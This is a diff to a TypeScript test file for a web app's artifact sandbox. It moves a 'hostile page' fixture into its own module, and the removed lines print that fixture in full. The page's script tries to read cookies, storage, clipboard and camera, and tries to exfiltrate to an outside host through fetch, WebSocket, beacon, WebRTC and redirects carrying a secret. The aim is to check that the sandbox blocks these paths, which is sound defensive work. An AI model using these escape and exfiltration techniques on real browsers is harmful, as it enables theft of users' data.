@@ -9,6 +9,7 @@ import { join } from "node:path";
 import { fileURLToPath } from "node:url";
 import { after, before, describe, it } from "node:test";
 import { Browser } from "../src/browser.ts";
+import { hostilePage } from "../src/hostile-page.ts";
 import { startSandbox, type Sandbox } from "../src/sandbox.ts";
 
 /**
@@ -20,75 +21,6 @@ import { startSandbox, type Sandbox } from "../src/sandbox.ts";
  */
 
 const REPO_ROOT = fileURLToPath(new URL("../../..", import.meta.url));
-
-/** Calls out as a video call would, which no rule about loading covers. */
-const callOut = (stun: number) =>
-  `(async () => { const peer = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:${stun}' }] }); peer.createDataChannel('x'); const found = new Promise((yes) => { peer.onicecandidate = (e) => e.candidate && yes(e.candidate.candidate); }); await peer.setLocalDescription(await peer.createOffer()); return found; })()`;
-
-/** Tries every way out it can think of, and says what came of each. */
-const hostilePage = (outside: string, stun: number) => `<!doctype html>
-<title>Hostile</title>
-<link rel="stylesheet" href="${outside}/style.css"><link rel="preload" as="fetch" href="${outside}/preload"><link rel="prefetch" href="${outside}/prefetch">
-<style>@font-face { font-family: x; src: url(${outside}/font) } body { font-family: x; background: url(${outside}/background) }</style>
-<img src="${outside}/img"><iframe src="${outside}/iframe"></iframe><object data="${outside}/object"></object><video src="${outside}/video"></video>
-<script src="${outside}/script.js"></script>
-<form id="form" action="${outside}/form" method="post"><input name="a" value="b"></form>
-<p id="ran">no</p>
-<script>
-const report = {};
-const attempt = async (name, run) => {
-  try {
-    const value = await Promise.race([run(), new Promise((_, no) => setTimeout(() => no(new Error("nothing happened")), 1500))]);
-    report[name] = "REACHED " + String(value).slice(0, 80);
-  } catch (error) { report[name] = "stopped"; }
-};
-document.getElementById("ran").textContent = "yes";
-(async () => {
-  await Promise.all([
-    attempt("localStorage", () => localStorage.length),
-    attempt("sessionStorage", () => sessionStorage.length),
-    attempt("cookie", () => document.cookie),
-    attempt("indexedDB", () => new Promise((yes, no) => { const r = indexedDB.open("x"); r.onsuccess = yes; r.onerror = no; })),
-    attempt("caches", () => caches.keys()),
-    attempt("serviceWorker", () => navigator.serviceWorker.register("/sw.js")),
-    attempt("parent document", () => parent.document.title),
-    attempt("parent storage", () => parent.localStorage.length),
-    attempt("parent address", () => top.location.href),
-    attempt("daemon", () => fetch("/sessions").then((r) => r.status)),
-    attempt("daemon health", () => fetch("/health").then((r) => r.status)),
-    attempt("fetch", () => fetch("${outside}/fetch", { mode: "no-cors" })),
-    attempt("xhr", () => new Promise((yes, no) => { const x = new XMLHttpRequest(); x.onload = yes; x.onerror = no; x.open("GET", "${outside}/xhr"); x.send(); })),
-    attempt("socket", () => new Promise((yes, no) => { const s = new WebSocket("${outside.replace("http", "ws")}/socket"); s.onopen = yes; s.onerror = no; })),
-    attempt("daemon socket", () => new Promise((yes, no) => { const s = new WebSocket("ws://" + new URL(document.baseURI).host + "/ws"); s.onopen = yes; s.onerror = no; })),
-    attempt("events", () => new Promise((yes, no) => { const s = new EventSource("${outside}/events"); s.onopen = yes; s.onerror = no; })),
-    attempt("late image", () => new Promise((yes, no) => { const i = new Image(); i.onload = yes; i.onerror = no; i.src = "${outside}/late?secret=1"; })),
-    attempt("import", () => import("${outside}/module.js")),
-    attempt("worker", () => new Promise((yes, no) => { const w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); w.onmessage = yes; w.onerror = no; })),
-    attempt("popup", () => { const w = window.open("${outside}/popup"); if (!w) throw 0; return "opened"; }),
-    attempt("clipboard", () => navigator.clipboard.readText()),
-    attempt("camera", () => navigator.mediaDevices.getUserMedia({ video: true })),
-    attempt("location", () => new Promise((yes, no) => navigator.geolocation.getCurrentPosition(yes, no))),
-    attempt("rtc", () => ${callOut(stun)}),
-    attempt("rtc in a frame", () => new Promise((yes, no) => {
-      const inner = document.createElement("iframe");
-      inner.srcdoc = "<script>(async () => ${callOut(stun)})().then((v) => parent.postMessage({ rtc: v }, '*'))</" + "script>";
-      addEventListener("message", (e) => e.data && e.data.rtc && yes(e.data.rtc));
-      document.body.append(inner);
-    })),
-  ]);
-  for (const [name, run] of Object.entries({
-    beacon: () => navigator.sendBeacon("${outside}/beacon", "x"),
-    form: () => document.getElementById("form").submit(),
-    top: () => { top.location = "${outside}/top"; },
-    "parent location": () => { parent.location.href = "${outside}/parent"; },
-    download: () => { const a = document.createElement("a"); a.href = "data:text/plain,x"; a.download = "x.txt"; document.body.append(a); a.click(); },
-    // Not a link anyone tapped, but it may ask as if one was.
-    "false link": () => parent.postMessage({ artifactLink: "javascript:document.title='owned'" }, "*"),
-  })) { try { run(); } catch {} }
-  parent.postMessage({ hostile: report }, "*");
-  setTimeout(() => { location.href = "${outside}/self?secret=1"; }, 300);
-})();
-</script>`;
 
 describe("artifacts in the web app", () => {
   const scratch = mkdtempSync(join(tmpdir(), "pios-artifact-smoke-"));
